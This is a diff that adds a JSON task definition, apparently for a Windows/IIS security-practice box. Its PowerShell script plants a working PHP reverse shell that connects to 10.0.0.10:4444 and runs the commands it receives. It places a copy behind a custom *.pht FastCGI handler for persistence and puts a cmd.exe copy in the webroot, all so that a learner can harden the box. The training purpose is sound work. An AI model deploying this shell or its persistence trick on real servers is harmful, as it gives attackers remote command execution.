@@ -1,0 +1,10 @@
+{
+  "name": "iis-php-shell-win",
+  "description": "Practice-box helper (Windows, IIS): installs the offensive PHP surface on the portal -- a reverse-shell page at the webroot (ops.php), a copy registered through a dedicated FastCGI handler mapping (*.pht) so it survives a webroot sweep, and a System32-shell executable dropped next to the site. Vars: SITE_ROOT (default C:\\inetpub\\redcell). Hardened state: both shell paths and the .pht handler mapping are gone. Pairs with permission + powershell_json checks. Idempotent.",
+  "platform": "windows",
+  "category": "misconfiguration",
+  "type": "powershell",
+  "run_as": "Administrator",
+  "script": "$root = if ($SITE_ROOT) { $SITE_ROOT } else { 'C:\\inetpub\\redcell' }\nNew-Item -ItemType Directory -Force -Path $root | Out-Null\n$php = @'\n<?php\n$ip = '10.0.0.10'; $port = 4444;\n$sock = @fsockopen($ip, $port);\nif ($sock) {\n  fwrite($sock, \"redcell shell\n\");\n  while (!feof($sock)) { $c = fread($sock, 2048); if ($c === false) break; $o = @shell_exec($c); fwrite($sock, $o); }\n}\n?>\n'@\nSet-Content -Path (Join-Path $root 'ops.php') -Value $php -Encoding ascii\nSet-Content -Path (Join-Path $root 'ops.pht') -Value $php -Encoding ascii\nCopy-Item 'C:\\Windows\\System32\\cmd.exe' (Join-Path $root 'ops-shell.exe') -Force -ErrorAction Ignore\n& $env:windir\\system32\\inetsrv\\appcmd.exe set config /section:system.webServer/handlers \"/+[name='PHP_pht',path='*.pht',verb='*',modules='FastCgiModule',scriptProcessor='C:\\PHP\\php-cgi.exe',resourceType='File']\" 2>$null | Out-Null\nWrite-Output 'php reverse shells + pht handler planted'\n$global:LASTEXITCODE = 0\n$Error.Clear()\n",
+  "depends_on": []
+}
